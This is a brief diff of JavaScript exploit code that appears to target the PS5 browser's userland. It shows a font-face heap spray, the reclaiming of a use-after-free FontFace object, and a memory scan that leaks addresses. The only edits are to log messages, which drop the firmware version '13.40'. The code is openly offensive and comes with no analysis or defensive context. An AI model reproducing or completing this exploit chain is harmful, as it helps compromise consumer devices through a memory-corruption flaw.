@@ -11,7 +11,7 @@ const spray_font_rule = @font-face { font-family: spray; src: local(Helvetica Bo
 const uaf_font_rule = @font-face { font-family: b; src: url(nonexistent-font.woff); unicode-range: U+0042; };
 
 export async function main() {
-logger.info("===PS5 13.40 USERLAND===");
+logger.info("===PS5 USERLAND===");
 
 const abs = new Array(spray_count);
 
@@ -74,7 +74,7 @@ if (fonts.length !== 2) {
 throw new Error("Unable to reclaim UAF FontFace !!");
 }
 
-logger.info("UAF Achieved on PS5 13.40!!");
+logger.info("UAF Achieved on PS5 fw!!");
 
 let uaf_font = undefined;
 for (const font of fonts) {
@@ -202,7 +202,7 @@ if (found && found_ffs) break;
 start += 0x100n;
 }
 
-logger.info("PS5 13.40 scanning complete, addresses leaked.");
+logger.info("PS5 fw scanning complete, addresses leaked.");
 }
 
 // Actual arbitrary read primitives integrated here (using uaf_view and rw.read8 from the exploit)
